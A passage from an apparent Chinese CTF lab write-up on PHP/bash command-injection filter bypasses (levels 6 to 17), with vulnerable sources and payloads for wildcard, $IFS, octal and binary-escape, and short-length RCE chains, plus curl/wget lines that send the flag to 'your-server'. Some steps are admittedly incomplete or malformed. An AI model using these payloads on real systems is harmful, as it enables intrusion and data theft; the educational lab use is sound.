+<p>关键点：正则 <code>[b-zA-Z_@#%^&amp;*:{}\-\+&lt;&gt;\"|</code>;[]]<code>过滤了大量字符，但**没有过滤数字 0-9、字母 a、</code>?<code>、</code>/<code>、</code>$<code>、</code>'`、空格**等。</p>
+<p>这意味着我们可以用 <code>/???/?a?</code> 来匹配命令路径（如 <code>/bin/cat</code>）。</p>
+<h3>解题方法</h3>
+<p>通过 <code>?</code> 通配符匹配 <code>/bin/cat</code> 命令路径：</p>
+<pre><code class="language-bash"># 在 Linux 终端中可验证
+$ echo /???/?a?
+/bin/cat /bin/tar
+# /???/?a? 可以匹配到 /bin/cat（因为 ? 匹配单个字符，a 精确匹配）
+
+# payload: 用通配符路径执行 cat 读取 flag
+?cmd=/???/?a? /??a?
+# /???/?a? → 匹配 /bin/cat
+# /??a? → 匹配 /flag
+
+# 或者使用 base64 读 flag
+?cmd=/???/?a??64 /??a?
+# /???/?a??64 → 匹配 /bin/base64
+# /??a? → 匹配 /flag
+</code></pre>
+<p><strong>为什么能这样匹配：</strong>
+- <code>/???/</code> 匹配包含恰好 3 个字符的目录，如 <code>/bin/</code>、<code>/etc/</code>
+- <code>/bin/cat</code> = <code>/???/?a?</code>：<code>???</code> 匹配 <code>bin</code>，<code>?a?</code> 匹配 <code>cat</code>（<code>?</code>=c, <code>a</code>=a, <code>?</code>=t）</p>
+<h3>其他可读文件的 Linux 命令</h3>
+<table>
+<thead>
+<tr>
+<th>命令</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>cat</code></td>
+<td>从第一行开始输出</td>
+</tr>
+<tr>
+<td><code>tac</code></td>
+<td>从最后一行倒序输出</td>
+</tr>
+<tr>
+<td><code>more</code> / <code>less</code></td>
+<td>分页显示</td>
+</tr>
+<tr>
+<td><code>head</code> / <code>tail</code></td>
+<td>显示头/尾几行</td>
+</tr>
+<tr>
+<td><code>nl</code></td>
+<td>带行号输出</td>
+</tr>
+<tr>
+<td><code>sort</code></td>
+<td>排序输出</td>
+</tr>
+<tr>
+<td><code>od</code></td>
+<td>以八进制/十六进制等格式输出</td>
+</tr>
+<tr>
+<td><code>rev</code></td>
+<td>反转每行字符顺序</td>
+</tr>
+<tr>
+<td><code>uniq</code></td>
+<td>过滤重复行</td>
+</tr>
+<tr>
+<td><code>base64</code></td>
+<td>Base64 编码/解码</td>
+</tr>
+<tr>
+<td><code>xxd</code></td>
+<td>十六进制 dump</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="level-7"></a>Level 7 — 空格过滤</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    if(preg_match(&quot;/flag| /&quot;, $cmd)){    // 同时过滤 &quot;flag&quot; 和 空格
+        die(&quot;WAF!&quot;);
+    }
+    system($cmd);
+}
+
+isset($_GET['cmd']) ? hello_shell($_GET['cmd']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>解题方法</h3>
+<p>同时需要绕过 <code>flag</code> 关键词和空格。下面是将 Level 5 的空格绕过方法应用到本题：</p>
+<h4>方法一：<code>$IFS</code> + 引号</h4>
+<pre><code class="language-bash">?cmd=cat${IFS}/fl&quot;&quot;ag
+?cmd=cat$IFS/fl&quot;&quot;ag
+</code></pre>
+<p><strong>原理：</strong> <code>$IFS</code> (Internal Field Separator) 是 shell 的内部字段分隔符变量，默认值为空格、制表符(TAB)和换行符。用 <code>${IFS}</code> 或 <code>$IFS</code> 可替代空格作为命令分隔符。<code>${IFS}</code> 用花括号明确变量名边界。</p>
+<h4>方法二：TAB 制表符 <code>%09</code></h4>
+<pre><code class="language-bash">?cmd=cat%09/fl&quot;&quot;ag
+</code></pre>
+<p><strong>原理：</strong> TAB (ASCII 0x09) 也是 <code>$IFS</code> 的默认分隔符之一。URL 编码为 <code>%09</code>。</p>
+<h4>方法三：重定向 <code>&lt;</code></h4>
+<pre><code class="language-bash">?cmd=cat&lt;/fl&quot;&quot;ag
+</code></pre>
+<p><strong>原理：</strong> <code>&lt;</code> 将文件内容重定向到命令的标准输入。<code>cat &lt; /flag</code> 等同于 <code>cat /flag</code>。</p>
+<h4>方法四：花括号 <code>{}</code>（仅 bash）</h4>
+<pre><code class="language-bash">?cmd={cat,/f'l'ag}
+</code></pre>
+<p><strong>原理：</strong> Bash 的大括号扩展 <code>{a,b}</code> 会展开为两个独立的参数。<code>{cat,/flag}</code> 展开为 <code>cat /flag</code>。</p>
+<h4>方法五：十六进制转义</h4>
+<pre><code class="language-bash">?cmd=X=$'cat\x20/flag'&amp;&amp;$X
+</code></pre>
+<p><strong>原理：</strong> <code>$'...'</code> 语法中 <code>\x20</code> 是空格的十六进制表示，赋值给变量 X 后执行 <code>$X</code>。</p>
+<h4>方法六：斜杠 <code>/</code> 也被过滤时的绕过</h4>
+<pre><code class="language-bash"># 使用 HOME 变量的第一个字符替代 /
+?cmd=cat ${HOME:0:1}flag
+# ${HOME} 通常是 /root 或 /home/user，取第一个字符就是 /
+
+# 使用 tr 命令转换
+?cmd=cat $(echo . | tr '!-0' '&quot;-1')flag
+# tr '!-0' '&quot;-1' 将 . 字符映射为 /
+</code></pre>
+<hr />
+<h2><a id="level-8"></a>Level 8 — 文件描述符和重定向</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    /* &gt;/dev/null 将不会有任何回显，但会回显错误，加上 2&gt;&amp;1 后连错误也会被屏蔽掉 */
+    system($cmd.&quot;&gt;/dev/null 2&gt;&amp;1&quot;);   // 输出被重定向到 /dev/null，看不到结果
+}
+
+isset($_GET['cmd']) ? hello_shell($_GET['cmd']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>命令的输出被 <code>&gt;/dev/null 2&gt;&amp;1</code> 重定向到 <code>/dev/null</code>（丢弃），<strong>页面看不到任何回显</strong>。但命令本身仍然会执行。这是一个<strong>无回显命令执行</strong>场景。</p>
+<h3>解题方法</h3>
+<h4>方法一：覆盖重定向</h4>
+<pre><code class="language-bash"># 把我们想要看到的结果重定向到标准输出
+?cmd=cat /flag 1&gt;&amp;0
+# 或者把结果写入 web 可访问的文件
+?cmd=cat /flag &gt; /var/www/html/result.txt
+# 然后访问 http://target/result.txt
+</code></pre>
+<h4>方法二：外带数据</h4>
+<pre><code class="language-bash"># 使用 curl 或 wget 将 flag 发送到自己的服务器
+?cmd=curl http://your-server/$(cat /flag|base64)
+?cmd=wget http://your-server/$(cat /flag)
+</code></pre>
+<h4>方法三：利用错误输出</h4>
+<pre><code class="language-bash"># 标准输出被屏蔽，但可以将结果重定向到标准错误输出
+?cmd=cat /flag &gt;&amp;2
+# 这会将 cat /flag 的输出重定向到 stderr (文件描述符 2)
+# 注意原本的 2&gt;&amp;1 把 stderr 也屏蔽了，需要先覆盖
+</code></pre>
+<h3>Linux 文件描述符详解</h3>
+<table>
+<thead>
+<tr>
+<th>描述符</th>
+<th>名称</th>
+<th>默认指向</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0</td>
+<td>stdin</td>
+<td>键盘输入</td>
+</tr>
+<tr>
+<td>1</td>
+<td>stdout</td>
+<td>终端屏幕输出</td>
+</tr>
+<tr>
+<td>2</td>
+<td>stderr</td>
+<td>终端屏幕输出</td>
+</tr>
+</tbody>
+</table>
+<p><strong>常用重定向操作：</strong></p>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>&gt;</code></td>
+<td>覆盖写入 (等同于 <code>1&gt;</code>)</td>
+</tr>
+<tr>
+<td><code>&lt;</code></td>
+<td>读取 (等同于 <code>0&lt;</code>)</td>
+</tr>
+<tr>
+<td><code>&gt;&gt;</code></td>
+<td>追加写入</td>
+</tr>
+<tr>
+<td><code>2&gt;&amp;1</code></td>
+<td>将 stderr 合并到 stdout</td>
+</tr>
+<tr>
+<td><code>1&gt;&amp;2</code></td>
+<td>将 stdout 合并到 stderr</td>
+</tr>
+<tr>
+<td><code>&gt;&amp;-</code></td>
+<td>关闭标准输出</td>
+</tr>
+<tr>
+<td><code>&gt;/dev/null</code></td>
+<td>丢弃输出</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="level-9"></a>Level 9 — 无字母命令执行：八进制转义</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    if(preg_match(&quot;/[A-Za-z\&quot;%*+,-.\/:;=&gt;?@[\]^`|]/&quot;, $cmd)){
+        die(&quot;WAF!&quot;);                     // 过滤了所有字母（大小写）
+    }
+    system($cmd);
+}
+
+isset($_GET['cmd']) ? hello_shell($_GET['cmd']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>Dockerfile 关键改动</h3>
+<pre><code class="language-dockerfile">FROM php:7.3-fpm-alpine
+
+RUN sed -i 's/dl-cdn.alpinelinux.org/mirrors.ustc.edu.cn/g' /etc/apk/repositories &amp;&amp;\
+    apk add --update --no-cache nginx bash
+
+# 关键：修改 sh 的软连接指向 bash
+RUN ln -sf /bin/bash /bin/sh
+</code></pre>
+<h3>漏洞分析</h3>
+<p>使用 PHP <code>system()</code> 函数时，底层调用的是 <code>/bin/sh -c "command"</code>。而 sh 通常是一个软连接：
+- <strong>Debian 系</strong> → sh 指向 dash
+- <strong>CentOS 系</strong> → sh 指向 bash
+- <strong>Alpine (本靶场镜像)</strong> → sh 指向 busybox</p>
+<p>本题的关键前置条件：Dockerfile 中 <code>RUN ln -sf /bin/bash /bin/sh</code> 将 sh 指向了 bash，因为八进制转义是 <strong>bash 特性</strong>，dash 和 busybox 都不支持。</p>
+<p>同时注意可用字符集：数字 <code>0-9</code>、<code>$</code>、<code>'</code>、<code>\</code>、空格、<code>#</code>、<code>(</code>、<code>)</code>、<code>!</code>、<code>{</code>、<code>}</code>、<code>&lt;</code>、<code>~</code>、<code>_</code></p>
+<h3>解题方法</h3>
+<pre><code class="language-bash"># 基本形式：A=$'\ooo' 将八进制解析为字符
+# 如 ls → $'\154\163'
+?cmd=$'\154\163'
+
+# 带参数命令需要分开写
+# cat /flag → 每个字符分别转为八进制
+?cmd=$'\143\141\164' $'\57\146\154\141\147'
+# 字母 c=143, a=141, t=164; / =057, f=146, l=154, a=141, g=147
+
+# 如果空格也被禁，可以用 &lt; 重定向
+?cmd=$'\143\141\164'&lt;$'\57\146\154\141\147'
+</code></pre>
+<p><strong>为什么不能写成一行：</strong></p>
+<pre><code class="language-bash">$'\143\141\164\40\57\146\154\141\147'
+# bash 解析为字符串 &quot;cat /flag&quot;，然后试图将其作为程序名查找，报 command not found
+# 必须将命令和参数分开，让 bash 分别解析为命令名和参数
+</code></pre>
+<p><strong>ASCII 八进制对照：</strong>
+- 小写字母 a-z = <code>\141</code> ~ <code>\172</code>
+- 大写字母 A-Z = <code>\101</code> ~ <code>\132</code>
+- 数字 0-9 = <code>\060</code> ~ <code>\071</code>
+- 空格 = <code>\040</code>
+- <code>/</code> = <code>\057</code></p>
+<hr />
+<h2><a id="level-10"></a>Level 10 — 无字母命令执行：二进制整数替换</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    if(preg_match(&quot;/[A-Za-z2-9\&quot;%*+,-.\/:;=&gt;?@[\]^`|]/&quot;, $cmd)){
+        die(&quot;WAF!&quot;);                     // 比 L9 多禁了数字 2-9
+    }
+    system($cmd);
+}
+
+isset($_GET['cmd']) ? hello_shell($_GET['cmd']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>比 Level 9 多过滤了数字 2-9，可用字符更少：<code>0</code> <code>1</code> <code>$</code> <code>'</code> <code>\</code> <code>&lt;</code> <code>(</code> <code>)</code> <code>#</code> <code>空格</code> <code>{</code> <code>}</code> <code>!</code> <code>~</code> <code>_</code></p>
+<p>核心原理：<code>$((2#binary))</code> — bash 支持用 <code>数字#值</code> 的格式表示任意进制数。<code>2#</code> 表示二进制。数字 2 可以用 <code>1&lt;&lt;1</code> 替换。</p>
+<h3>解题方法</h3>
+<p><strong>构造步骤：</strong></p>
+<ol>
+<li>取字符的 ASCII 值的八进制表示</li>
+<li>将八进制值视为十进制数，转为二进制</li>
+<li>用 <code>$((2#binary))</code> 包裹二进制数</li>
+<li>在最外层套上 <code>$\'\\xxx\\xxx\'</code> 的八进制转义</li>
+<li>用 Here String <code>$0&lt;&lt;&lt;...</code> 再解析一次使八进制生效</li>
+</ol>
+<p><strong>以 <code>ls</code> 命令为例：</strong></p>
+<pre><code class="language-bash"># l → ASCII 108 → 八进制 154 → 十进制 154 → 二进制 10011010
+# s → ASCII 115 → 八进制 163 → 十进制 163 → 二进制 10100011
+
+# 完整 payload
+?cmd=$0&lt;&lt;&lt;$\'\\$(($((1&lt;&lt;1))#10011010))\\$(($((1&lt;&lt;1))#10100011))\'
+</code></pre>
+<p><strong>带参数命令（如 cat /flag）：</strong></p>
+<p>需要<strong>两次</strong> Here String 嵌套：</p>
+<pre><code class="language-bash">?cmd=$0&lt;&lt;&lt;$0\&lt;\&lt;\&lt;\$\'\\$(($((1&lt;&lt;1))#binary_c))...\\$(($((1&lt;&lt;1))#binary_g))\'
+</code></pre>
+<p><strong>为什么需要 Here String 两次：</strong></p>
+<ul>
+<li>第一次 <code>&lt;&lt;&lt;</code>：传递整个转义字符串</li>
+<li>bash 解析八进制转义，得到 <code>cat /flag</code> 字符串</li>
+<li>第二次 <code>&lt;&lt;&lt;</code>：将得到的字符串作为命令再次执行</li>
+</ul>
+<p><strong>更多细节请参考：</strong> <a href="https://probiusofficial.github.io/bashFuck/">BashFuck 在线生成器</a></p>
+<hr />
+<h2><a id="level-11"></a>Level 11 — 数字 1 的特殊变量替换</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    if(preg_match(&quot;/[A-Za-z1-9\&quot;%*+,-.\/:;=&gt;?@[\]^`|]/&quot;, $cmd)){
+        die(&quot;WAF!&quot;);                     // 比 L10 多禁了数字 1
+    }
+    system($cmd);
+}
+
+isset($_POST['cmd']) ? hello_shell($_POST['cmd']) : null;
+// 注意：改为 POST 传参，因为 payload 长度可能超出 GET 限制
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>在 Level 10 基础上进一步过滤了 <code>1</code>。需要用其他方式表示数字 1。</p>
+<h3>关键变量：<code>${##}</code> = 1</h3>
+<p>原理：
+- <code>${#}</code> → 传递给脚本的参数个数。<code>system()</code> 启动的 shell 没有参数，所以 <code>#</code> = 0
+- <code>${##}</code> → 这是一个复合扩展。先解析 <code>${#}</code> = <code>"0"</code>，然后 <code>${#</code> 对外层的 <code>}</code> 内的变量名 <code>#</code> 求<strong>字符串长度</strong>。<code>"0"</code> 的长度 = 1
+- 所以 <code>${##}</code> = 1 ✓</p>
+<h3>解题方法</h3>
+<p>将 Level 10 payload 中的所有 <code>1</code> 替换为 <code>${##}</code>：</p>
+<pre><code>原来的 1:  $((1&lt;&lt;1))#10100011
+替换后:    $(($(1&lt;&lt;1))#${##}0100011)
+</code></pre>
+<p>完整形式（<code>ls</code> 命令）：</p>
+<pre><code class="language-bash">?cmd=$0&lt;&lt;&lt;$0\&lt;\&lt;\&lt;\$\'\\$(($((${##}&lt;&lt;${##}))#${##}00${##}${##}0${##}0))\\$(($((${##}&lt;&lt;${##}))#${##}0${##}000${##}${##}))\'
+</code></pre>
+<hr />
+<h2><a id="level-12"></a>Level 12 — 数字 0 的特殊变量替换</h2>
+<h3>源码</h3>
+<pre><code class="language-python"># src/app.py — 使用 Flask + subprocess 而非 PHP
+from flask import Flask, request, render_template_string, send_from_directory
+import re
+import subprocess
+
+app = Flask(__name__)
+
+@app.route('/', methods=['GET', 'POST'])
+def terminal():
+    output = '''...'''
+    if request.method == 'POST':
+        command = request.form['command']
+        if re.search(r'[A-Za-z0-9\&quot;%*+,-.\/:;=&gt;?@[\]^`|&amp;_~]', command):
+           output = &quot;Command blocked by WAF!&quot;
+        else:
+            try:
+                output = subprocess.check_output(
+                    ['bash', '-c', command],
+                    stderr=subprocess.STDOUT, text=True
+                )
+            except subprocess.CalledProcessError as e:
+                output = e.output
+        return render_template_string(TEMPLATE, command=command, output=output)
+    return render_template_string(TEMPLATE, command=&quot;&quot;, output=output)
+</code></pre>
+<h3>漏洞分析</h3>
+<p><strong>为什么不用 PHP？</strong> 因为 PHP 的 <code>system()</code> 函数无法提供完全一致的 Bash 环境，<code>${!#}</code> 等间接扩展特性在 PHP 的 <code>system()</code> 中无法正常使用。LEvel 12 改用 Flask 的 <code>subprocess.check_output(['bash', '-c', command])</code> 直接调用 bash。</p>
+<p><strong>WAF 规则：</strong> 过滤了 <code>A-Za-z0-9</code>，即所有字母和数字全部被封。可用字符包括：<code>!</code> <code>$</code> <code>#</code> <code>'</code> <code>(</code> <code>)</code> <code>&lt;</code> <code>\</code> <code>{</code> <code>}</code> 空格</p>
+<h3>关键变量：<code>${!#}</code> = bash (输出为空再经 Here String 解析)</h3>
+<p>在 Level 11 我们有了 <code>${##}</code> = 1。现在需要替换 0。</p>
+<ul>
+<li>原本 <code>${#}</code> = 0</li>
+<li><code>${!#}</code> 是间接扩展：先用 <code>${#}</code> 得到 0，然后 <code>${!0}</code> 在 bash 中等同于 <code>$0</code>，即当前 shell 的名称</li>
+<li>但在 sh 中 <code>0</code> 实际上是脚本名设为 <code>sh</code>，取长度得不到期望结果</li>
+<li>这就是为什么要用 Flask + subprocess 直接调 bash</li>
+</ul>
+<p><strong>完全替换后的 payload（<code>ls</code> 命令）：</strong></p>
+<pre><code class="language-bash">${!#}&lt;&lt;&lt;${!#}\&lt;\&lt;\&lt;\$\'\\$(($((${##}&lt;&lt;${##}))#${##}${#}${#}${##}${##}${#}${##}${#}))\\$(($((${##}&lt;&lt;${##}))#${##}${#}${##}${#}${#}${#}${##}${##}))\'
+</code></pre>
+<p><strong>字符替换对照：</strong>
+- <code>0</code> → <code>${#}</code>
+- <code>1</code> → <code>${##}</code></p>
+<hr />
+<h2><a id="level-13"></a>Level 13 — 特殊扩展替换任意数字</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    if(preg_match(&quot;/[A-Za-z0-9\&quot;%*+,-.\/:;&gt;?@[\]^`|]/&quot;, $cmd)){
+        die(&quot;WAF!&quot;);                     // 禁了所有字母和数字，还禁了更多符号
+    }
+    system($cmd);
+}
+
+isset($_GET['cmd']) ? hello_shell($_GET['cmd']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>在 Level 10-12 中，我们依赖 <code>$((2#binary))</code> 中的 <code>#</code>。如果 <code>#</code> 被禁用怎么办？</p>
+<p>本题的替代方案：用<strong>多个 <code>-1</code> 的叠加再取反</strong>来构造任意数字 0-7。</p>
+<h3>核心原理</h3>
+<pre><code class="language-bash">echo $(())                        # 空运算 = 0
+echo $((~$(())))                  # ~0 = -1
+echo $(($((~$(())))$((~$(())))))  # -1 + -1 = -2
+echo $((~$(($((~$(())))$((~$(())))))))  # ~(-2) = 1
+</code></pre>
+<p><strong>构造数字 0-7 的公式：</strong></p>
+<pre><code class="language-bash">0 = $(())                          # 空运算
+1 = $((~$(($((~$(())))$((~$(())))))))  # ~(-2) = 1
+2 = $((~$(($((~$(())))$((~$(())))$((~$(())))))))  # ~(-3) = 2
+3 = $((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))))))  # ~(-4) = 3
+# ... 以此类推，每多一个 $((~$(()))) 就多一个 -1，取反后得到递增的正数
+</code></pre>
+<h3>解题方法</h3>
+<pre><code class="language-bash"># 1. 先设置 __=$(())，让 __ 的值为 0
+# 2. 通过 ${!__} 拿到 &quot;sh&quot; 字符串
+# 3. 用 &amp;&amp; 连接两条命令
+
+__=$(())&amp;&amp;${!__}&lt;&lt;&lt;${!__}\&lt;\&lt;\&lt;\$\'\\$((~$(($((~$(())))$((~$(())))))))$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))))))$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))))))\\$((~$(($((~$(())))$((~$(())))))))$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))))))$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))))))\'
+# 对应：sh&lt;&lt;&lt;sh&lt;&lt;&lt;$'\154\163'
+</code></pre>
+<p><strong>为什么需要 &amp;&amp; 连接两条命令：</strong>
+1. <code>__=$(())</code> — 在 shell 中设置变量 <code>__</code> 的值为 0
+2. <code>${!__}</code> — 间接展开 <code>__</code> 得到 0，然后 <code>${!0}</code> 就是 <code>$0</code> = <code>sh</code></p>
+<p>因为不能使用字母命名变量（<code>__</code> 两个下划线符合 bash 变量命名规则：下划线或字母开头，可包含下划线、字母、数字），且 <code>&amp;&amp;</code> 未被过滤。</p>
+<hr />
+<h2><a id="level-14"></a>Level 14 — 长度限制：7字符 RCE</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+highlight_file(__FILE__);
+
+if(isset($_GET[1]) &amp;&amp; strlen($_GET[1]) &lt; 8){
+    echo strlen($_GET[1]);
+    echo '&lt;hr/&gt;';
+    echo shell_exec($_GET[1]);
+}else{
+    exit('too long');
+}
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>每次输入最多 7 个字符，通过 <code>shell_exec()</code> 执行。需要在极其有限的长度下实现任意命令执行。</p>
+<h3>核心技巧</h3>
+<pre><code class="language-bash">&gt;a          # 创建空文件 a（5个字符内）
+ls -t       # 按修改时间排序（最新的在前）
+sh a        # 把文件 a 中的每一行作为命令执行
+# 使用 \ 实现命令换行拼接
+</code></pre>
+<h3>解题方法（完整攻击链）</h3>
+<p>假设我们要执行 <code>cat /flag</code>：</p>
+<p><strong>Step 1：分段写入命令片段</strong></p>
+<pre><code class="language-bash"># 每次请求写入一个文件名，利用 \ 实现换行续接
+?1=&gt;l\       # 创建文件 &quot;l\&quot;（\ 是换行转义）
+?1=&gt;s\       # 创建文件 &quot;s\&quot;
+?1=&gt;\ \       # 创建文件 &quot; \&quot;（空格后面接更多内容时用）
+?1=&gt;-t\      # 创建文件 &quot;-t\&quot;
+?1=&gt;\&gt;a      # 创建文件 &quot;&gt;a&quot;（这是 ls -t &gt; a 的最后一部分）
+?1=&gt;sh\      # 创建文件 &quot;sh\&quot;
+?1=&gt;ba\      # 创建文件 &quot;ba\&quot; （base64 编码思路）
+?1=&gt;se\      # 创建文件 &quot;se\&quot;
+?1=&gt;64\      # 创建文件 &quot;64\&quot;
+?1=&gt;\ /?a?   # 创建文件 &quot; /?a?&quot;（/flag 的通配符形式）
+</code></pre>
+<p><strong>Step 2：聚合</strong></p>
+<pre><code class="language-bash">?1=ls -t&gt;a   # 将 ls -t 的输出（即文件名列表，按时间倒序）写入文件 a
+</code></pre>
+<p><strong>Step 3：执行</strong></p>
+<pre><code class="language-bash">?1=sh a      # 执行 a 文件中的命令
+</code></pre>
+<p>当 <code>ls -t &gt; a</code> 执行时，所有创建的文件名按照修改时间从晚到早排列，形成类似这样的内容：</p>
+<pre><code>sh
+l\
+s\
+ -t\
+&gt;a
+base64\   # 或 cat\
+ /?a?
+</code></pre>
+<p>然后 <code>sh a</code> 执行时，<code>\</code> 会将行连接起来，最终执行的是 <code>ls -t &gt; a</code> 和完整的读取命令。</p>
+<p><strong>更高效的做法 — 使用 base64：</strong></p>
+<pre><code class="language-bash"># 先通过短命令写入一个包含 base64 编码命令的文件
+&gt;f\
+&gt;lag\
+&gt;\n*
+&gt;w\
+&gt;\nf\
+&gt;la\
+&gt;g?\
+&gt;?a?\
+&gt;??\
+&gt;/?\
+&gt;\n\
+&gt;\x20\
+&gt;?4\
+&gt;6?\
+&gt;??\
+&gt;?6\
+&gt;se\
+&gt;ba\
+&gt;\|\
+ls -t&gt;a
+sh a
+# 最终 a 文件内容类似: base64 /flag &gt; /var/www/html/result.txt
+</code></pre>
+<hr />
+<h2><a id="level-15"></a>Level 15 — 长度限制：5字符 RCE</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+$sandbox = '/www/sandbox/' . md5(&quot;orange&quot; . $_SERVER['REMOTE_ADDR']);
+@mkdir($sandbox);                       # 为每个 IP 创建独立沙箱
+@chdir($sandbox);                       # 切换工作目录到沙箱
+if (isset($_GET['cmd']) &amp;&amp; strlen($_GET['cmd']) &lt;= 5) {
+    @exec($_GET['cmd']);                # exec() 无回显
+} else if (isset($_GET['reset'])) {
+    @exec('/bin/rm -rf ' . $sandbox);   # 重置沙箱
+}
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>相比 Level 14：
+- 字符限制更严格：≤ 5 个字符
+- 使用 <code>exec()</code> 无回显，需要外带或将结果写入文件
+- 每个 IP 有独立沙箱目录，避免干扰</p>
+<h3>解题方法</h3>
+<p>核心思路与 7 字符 RCE 相同，但命令更紧凑：</p>
+<p><strong>Step 1：利用 <code>rev</code> 命令反转文件名</strong></p>
+<pre><code class="language-bash"># 基本命令最大 5 字符
+?cmd=&gt;dir    # 创建文件 &quot;dir&quot;
+?cmd=*&gt;v     # * 通配符匹配所有文件（即 &quot;dir&quot;），&gt;v 输出重定向
+             # 如果 dir 内容为字符串，* 会执行它，输出写入 v
+?cmd=rev v   # 反转文件 v 的内容
+</code></pre>
+<p><strong>Step 2：利用 <code>ls -t</code> + <code>sh</code> 执行链</strong></p>
+<pre><code class="language-bash">?cmd=&gt;l\     # 创建文件
+?cmd=&gt;s\     # 创建文件
+?cmd=&gt;\ \
+?cmd=&gt;-t\
+?cmd=&gt;\&gt;a
+?cmd=ls -t&gt;a  # 聚集
+?cmd=sh a     # 执行
+</code></pre>
+<p><strong>Step 3：写入 Web 可访问路径</strong></p>
+<p>由于 <code>exec()</code> 无回显，最终需要将 flag 复制到 web 目录：</p>
+<pre><code class="language-bash">cat /flag &gt; /var/www/html/flag.txt
+# 然后直接访问 http://target/flag.txt
+</code></pre>
+<p>具体做法是把命令分段、用 <code>\</code> 拼接、<code>ls -t</code> 聚合，与 Level 14 相同但每个命令长度 ≤ 5。</p>
+<p><strong>扩展 — 使用 <code>wget</code> 外带：</strong></p>
+<pre><code class="language-bash">wget your-server/$(cat /flag)
+</code></pre>
+<hr />
+<h2><a id="level-16"></a>Level 16 — 长度限制：4字符 RCE</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+$sandbox = '/www/sandbox/' . md5(&quot;orange&quot; . $_SERVER['REMOTE_ADDR']);
+@mkdir($sandbox);
+@chdir($sandbox);
+if (isset($_GET['cmd']) &amp;&amp; strlen($_GET['cmd']) &lt;= 4) {     # 限制 ≤ 4 字符！
+    @exec($_GET['cmd']);
+} else if (isset($_GET['reset'])) {
+    @exec('/bin/rm -rf ' . $sandbox);
+}
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>只有 4 个字符！这是从 <a href="https://github.com/orangetw/My-CTF-Web-Challenges">HITCON 2017 BabyFirst-Revenge-v2</a> 衍生而来的极限挑战。</p>
+<p>在这种限制下，每个命令最多 4 字符，基本只能做：
+- <code>&gt;xxx</code> — 创建文件
+- <code>ls</code> — 列出目录
+- <code>*</code> — 通配符匹配</p>
+<h3>解题方法</h3>
+<p><strong>核心思路：</strong> 利用文件内容本身作为命令来源，配合通配符 <code>*</code> 自执行。</p>
+<p><strong>Step 1：利用 <code>dir</code> 写入</strong></p>
+<pre><code class="language-bash"># dir 命令在 ls 不可用（超出4字符）时的替代
+?cmd=&gt;dir    # 创建文件 &quot;dir&quot;（内容 &quot;dir\n&quot;）
+?cmd=*&gt;v     # 通配符 * 匹配到 &quot;dir&quot;，&gt;v 重定向到文件 v
+             # 执行时实际运行: dir &gt; v，相当于 ls &gt; v
+</code></pre>
+<p><strong>Step 2：逐字节构造命令</strong></p>
+<p>由于只能创建文件，利用 <code>rev</code> 命令：</p>
+<pre><code class="language-bash"># rev 是 3 字符，符合要求！
+&gt;rev        # 创建文件
+*&gt;v         # 执行 rev &gt; v
+</code></pre>
+<p><strong>Step 3：完整攻击链</strong></p>
+<pre><code class="language-bash">&gt;w\           # 建立 base64 编码的命令分段
+&gt;f\           
+&gt;lag\         
+&gt; *\          
+&gt;\|\          
+&gt;?4           
+&gt;6?           
+&gt;??           
+&gt;?6           
+&gt;se           
+&gt;ba           
+&gt; *\          
+&gt;\|\          
+&gt;te           
+&gt;?a?           
+&gt; -\          
+&gt; x           
+&gt; x           
+&gt;?d?          
+&gt;??           
+&gt;/?           
+ls -t&gt;a       # 注意！&quot;ls -t&gt;a&quot; 是 7 个字符，在这里不可用
+# 需要用更短的方式或分段执行
+</code></pre>
+<p>这是一个非常精致的技巧，需要：
+1. 通过 <code>&gt;xxx</code> 创建以命令片段命名的文件
+2. 利用 <code>ls &gt;&gt; a</code> 等方式聚合文件名
+3. 利用 <code>*</code> 通配符执行文件内容</p>
+<p>详细操作请参考 <a href="https://github.com/orangetw/My-CTF-Web-Challenges">HITCON 2017 writeup</a>。</p>
+<hr />
+<h2><a id="level-17"></a>Level 17 — PHP 命令执行函数</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+session_start();
+
+function hello_ctf($function, $content){
+    if($function == '``'){
+        $code = '`'.$content.'`';
+        echo &quot;Your Code: $code &lt;br&gt;&quot;;
